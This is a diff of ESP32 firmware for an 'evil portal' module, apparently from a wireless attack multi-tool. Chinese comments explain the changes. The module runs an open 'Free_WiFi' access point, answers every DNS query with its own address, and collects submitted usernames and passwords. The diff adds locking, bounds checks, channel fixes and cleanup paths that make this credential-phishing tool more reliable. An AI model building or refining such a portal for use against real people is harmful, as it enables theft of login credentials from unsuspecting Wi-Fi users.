@@ -94,7 +94,9 @@ void mod_evilportal_get_status(mod_evilportal_status_t *out)
 
 void mod_evilportal_note_http(void)
 {
+    portENTER_CRITICAL(&s_lock);
     s_http_hits++;
+    portEXIT_CRITICAL(&s_lock);
 }
 
 bool mod_evilportal_submit(const char *user, const char *pass)
@@ -117,7 +119,11 @@ bool mod_evilportal_submit(const char *user, const char *pass)
     }
     portEXIT_CRITICAL(&s_lock);
     if (ok) {
-        printf("EVT:evilportal.cred:{\"count\":%d,\"user\":\"%s\"}\n", s_cred_count, user);
+        int count;
+        portENTER_CRITICAL(&s_lock);
+        count = s_cred_count;
+        portEXIT_CRITICAL(&s_lock);
+        printf("EVT:evilportal.cred:{\"count\":%d,\"user\":\"%s\"}\n", count, user);
     }
     return ok;
 }
@@ -133,13 +139,16 @@ int mod_evilportal_cred_count(void)
 
 bool mod_evilportal_get_cred(int index, mod_evilportal_cred_t *out)
 {
-    if (out == NULL || index < 0 || index >= s_cred_count) {
+    if (out == NULL || index < 0) {
         return false;
     }
     portENTER_CRITICAL(&s_lock);
-    *out = s_creds[index];
+    bool found = index < s_cred_count;
+    if (found) {
+        *out = s_creds[index];
+    }
     portEXIT_CRITICAL(&s_lock);
-    return true;
+    return found;
 }
 
 /* 构造 DNS 应答：任意 A 查询 -> 192.168.4.1；其他类型 NOERROR 空应答 */
@@ -199,12 +208,7 @@ static void dns_task(void *arg)
     int fd = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
     if (fd < 0) {
         ESP_LOGE(TAG, "socket failed");
-        s_running = false;
-        s_done = true;
-        chimera_radio_release("evilportal");
-        s_task = NULL;
-        vTaskDelete(NULL);
-        return;
+        goto fail;
     }
     struct sockaddr_in addr;
     memset(&addr, 0, sizeof(addr));
@@ -214,12 +218,7 @@ static void dns_task(void *arg)
     if (bind(fd, (struct sockaddr *)&addr, sizeof(addr)) < 0) {
         ESP_LOGE(TAG, "bind :53 failed");
         close(fd);
-        s_running = false;
-        s_done = true;
-        chimera_radio_release("evilportal");
-        s_task = NULL;
-        vTaskDelete(NULL);
-        return;
+        goto fail;
     }
 
     uint8_t req[512];
@@ -239,14 +238,36 @@ static void dns_task(void *arg)
         if (n <= 0) {
             continue;
         }
+        portENTER_CRITICAL(&s_lock);
         s_dns_queries++;
+        portEXIT_CRITICAL(&s_lock);
         int rl = dns_build_reply(req, n, resp, sizeof(resp));
         if (rl > 0) {
             (void)sendto(fd, resp, (size_t)rl, 0, (struct sockaddr *)&from, flen);
         }
     }
     close(fd);
+    portENTER_CRITICAL(&s_lock);
     s_task = NULL;
+    portEXIT_CRITICAL(&s_lock);
+    vTaskDelete(NULL);
+    return;
+
+fail:
+    /*
+     * DNS 任务起不来时不能把开放热点留在空中：恢复默认 AP 并释放射频锁。
+     * （旧实现只清了 running 标志，热点 "Free_WiFi" 继续广播但 DNS 已死。）
+     */
+    s_have_saved = false;
+    (void)radio_core_restore_default_ap();
+    portENTER_CRITICAL(&s_lock);
+    s_running = false;
+    s_done = true;
+    s_stop_req = false;
+    s_task = NULL;
+    portEXIT_CRITICAL(&s_lock);
+    printf("EVT:task.state:{\"tool\":\"evilportal\",\"state\":\"error\"}\n");
+    chimera_radio_release("evilportal");
     vTaskDelete(NULL);
 }
 
@@ -271,7 +292,12 @@ esp_err_t mod_evilportal_start(void)
         s_have_saved = true;
     }
 
-    (void)radio_core_set_band(RADIO_BAND_2G);
+    esp_err_t err = radio_core_set_band(RADIO_BAND_2G);
+    if (err != ESP_OK) {
+        ESP_LOGE(TAG, "set 2.4G band failed: %s", esp_err_to_name(err));
+        chimera_radio_release("evilportal");
+        return err;
+    }
 
     wifi_config_t p;
     memset(&p, 0, sizeof(p));
@@ -284,9 +310,21 @@ esp_err_t mod_evilportal_start(void)
     p.ap.ssid_hidden = 0;
     p.ap.pmf_cfg.capable = false;
     p.ap.pmf_cfg.required = false;
-    esp_err_t err = esp_wifi_set_config(WIFI_IF_AP, &p);
+    err = esp_wifi_set_config(WIFI_IF_AP, &p);
     if (err != ESP_OK) {
         ESP_LOGE(TAG, "set portal AP config failed: %s", esp_err_to_name(err));
+        chimera_radio_release("evilportal");
+        return err;
+    }
+    /*
+     * 切 band 后驱动会把射频信道复位（2.4G -> 默认 1），只写 AP 配置里的 channel
+     * 不保证当前射频就在该信道：必须显式 set_channel（与 radio_core_start_ap 一致），
+     * 否则门户 Beacon 与实际信道可能不一致，客户端搜不到热点。
+     */
+    err = radio_core_set_channel(p.ap.channel);
+    if (err != ESP_OK) {
+        ESP_LOGE(TAG, "set portal channel %u failed: %s", (unsigned)p.ap.channel, esp_err_to_name(err));
+        (void)radio_core_restore_default_ap();
         chimera_radio_release("evilportal");
         return err;
     }
@@ -302,9 +340,8 @@ esp_err_t mod_evilportal_start(void)
     s_done = false;
     if (xTaskCreate(dns_task, "portal_dns", PORTAL_TASK_STACK, NULL, PORTAL_TASK_PRIO, &s_task) != pdPASS) {
         s_running = false;
-        if (s_have_saved) {
-            (void)esp_wifi_set_config(WIFI_IF_AP, &s_saved_ap);
-        }
+        s_have_saved = false;
+        (void)radio_core_restore_default_ap();
         chimera_radio_release("evilportal");
         return ESP_ERR_NO_MEM;
     }
@@ -326,13 +363,13 @@ esp_err_t mod_evilportal_stop(void)
     s_running = false;
     s_done = true;
 
-    if (s_have_saved) {
-        (void)radio_core_set_band(RADIO_BAND_2G);
-        (void)esp_wifi_set_config(WIFI_IF_AP, &s_saved_ap);
-        s_have_saved = false;
-    } else {
-        (void)radio_core_restore_default_ap();
-    }
+    /*
+     * 统一走 radio_core_restore_default_ap()：它同时负责切回 2.4G、恢复配置和
+     * 把射频信道设回 AP 信道，并同步 radio_core 内部状态。旧代码直接 set_config(saved)
+     * 不设信道，切 band 之后热点可能停在默认信道 1。
+     */
+    s_have_saved = false;
+    (void)radio_core_restore_default_ap();
     chimera_radio_release("evilportal");
     ESP_LOGI(TAG, "evil portal stopped, AP restored");
     printf("EVT:task.state:{\"tool\":\"evilportal\",\"state\":\"done\"}\n");
